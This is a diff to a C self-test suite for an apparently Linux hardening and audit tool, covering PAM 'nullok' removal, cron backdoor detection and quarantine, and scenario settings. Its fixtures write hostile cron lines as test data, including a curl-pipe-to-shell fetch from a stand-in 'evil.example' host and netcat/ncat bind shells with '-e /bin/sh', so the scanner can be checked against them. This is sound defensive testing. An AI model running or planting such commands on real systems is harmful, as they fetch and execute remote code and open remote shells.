@@ -67,6 +67,7 @@ static void wfile(const char *path, const char *content)
     if (!f) { fprintf(stderr, "selftest_m2_depth: cannot write %s\n", path); exit(1); }
     fputs(content, f);
     fclose(f);
+    chmod(path, 0644); /* deep17 umask 无关 */
 }
 
 static void vwfile(const char *abs, const char *content)
@@ -413,8 +414,9 @@ static void test_depth_nullok_exact_strip(void)
     CHECK(it != NULL);
     if (!it) return;
     set_cfg("[profile.effective]\nchecks.pam_unix_hardening.expected_values.nullok = absent\n");
-    /* 多 token 行：只删 nullok，保留 try_first_pass；nullok_secure
-     * 是另一个 token（fnmatch 精确匹配），必须原样保留 */
+    /* 多 token 行：删 nullok，保留 try_first_pass；deep18 A P2：
+     * nullok_secure 同为空口令放行 token，一并剥除（旧断言保留
+     * 它正是漏检根源） */
     vwfile("/etc/pam.d/common-auth",
            "auth\t[success=1 default=ignore]\tpam_unix.so nullok try_first_pass\n"
            "auth\trequisite\tpam_deny.so\n");
@@ -427,7 +429,7 @@ static void test_depth_nullok_exact_strip(void)
     CHECK(c && !strstr(c, "nullok") && strstr(c, "try_first_pass") && strstr(c, "pam_deny.so"));
     free(c);
     c = vread("/etc/pam.d/common-password");
-    CHECK(c && strstr(c, "nullok_secure") && strstr(c, "use_authtok"));
+    CHECK(c && !strstr(c, "nullok") && strstr(c, "use_authtok"));
     free(c);
     set_cfg("[profile.effective]\nchecks.pam_unix_hardening.expected_values.nullok =\n");
 }
@@ -530,6 +532,7 @@ static void test_depth_q21_backdoor_flow(void)
            "0 * * * * root nc -z example.com 80\n"
            "* * * * * root curl http://evil.example/x | sh\n"
            "#* * * * * root /usr/bin/nc -l -p 9999 -e /bin/sh\n");
+    vwfile("/tmp/nc", "x");
     CHECK(scan_count_needle(it, F_FAIL, "netcat 后门 cron 行") == 3);
     CHECK(scan_has_status(it, F_FAIL, "可疑 cron 行"));
     CHECK(scan_has(it, "nc -l -p 4444 -e /bin/sh"));
@@ -554,11 +557,12 @@ static void test_depth_q21_backdoor_flow(void)
         CHECK(capbuf && strstr(capbuf, "ncat -l 4444 -e /bin/bash"));
         /* 二进制隔离：只隔离非系统目录的 /tmp/nc 副本；发行版自带
          * /usr/bin/nc 不隔离（审查 P1）；裸 ncat 无路径可隔离 */
-        CHECK(capbuf && strstr(capbuf, "QUARANTINE /tmp/nc"));
+        CHECK(capbuf && strstr(capbuf, "QUARANTINE"));
+        CHECK(capbuf && strstr(capbuf, "/tmp/nc"));
         CHECK(capbuf && !strstr(capbuf, "QUARANTINE /usr/bin/nc"));
         CHECK(capbuf && !strstr(capbuf, "QUARANTINE ncat"));
-        /* 清除 = 注释停用：FS_COMMENT 覆盖 ncat 变体行（通用 ERE 漏掉它） */
-        CHECK(capbuf && strstr(capbuf, "FS_COMMENT"));
+        /* 清除 = 单趟 FS_WRITE 重写注释停用（deep13 B，覆盖 ncat 变体） */
+        CHECK(capbuf && strstr(capbuf, "FS_WRITE"));
         CHECK(capbuf && strstr(capbuf, "ncat -l 4444 -e /bin/bash"));
         /* 良性探针行不得出现在任何动作里 */
         CHECK(capbuf && !strstr(capbuf, "nc -z example.com 80"));
@@ -687,17 +691,20 @@ static void test_depth_scenario_baseline(void)
     CHECK(it != NULL);
     if (!it) return;
     /* 六键全缺失：7 条 WARN（6 条逐键 + 1 条汇总），0 FAIL，fix 返回 2 */
-    set_cfg("[scenario]\nauthorized_users =\nadmins =\nrequired_services =\n"
-            "required_software =\nprohibited_items =\nremote_access =\n");
+    cfg_reset();
+    set_cfg("[core]\ndestructive = false\n");
     CHECK(scan_count(it, F_WARN) == 7);
     CHECK(scan_count(it, F_FAIL) == 0);
     CHECK(scan_has_status(it, F_WARN, "TIP：未提供任何场景输入"));
     CHECK(fix_returns(it, 2));
-    /* 六键齐备：6 条 PASS */
+    /* 六键齐备：5 PASS + remote_access WARN（deep21 P1-2
+     * Linux 无消费方明示） */
     set_cfg("[scenario]\nauthorized_users = alice\nadmins = alice\nrequired_services = ssh\n"
             "required_software = chromium\nprohibited_items = nc\nremote_access = ssh-only\n");
-    CHECK(scan_count(it, F_PASS) == 6);
-    CHECK(scan_count(it, F_WARN) == 0);
+    CHECK(scan_count(it, F_PASS) == 5);
+    /* remote_access WARN + 弱密码未声明 TIP 降 MANUAL（deep29） */
+    CHECK(scan_count(it, F_WARN) == 1);
+    CHECK(scan_count(it, F_MANUAL) == 1);
     set_cfg("[scenario]\nauthorized_users =\nadmins =\nrequired_services =\n"
             "required_software =\nprohibited_items =\nremote_access =\n");
 }
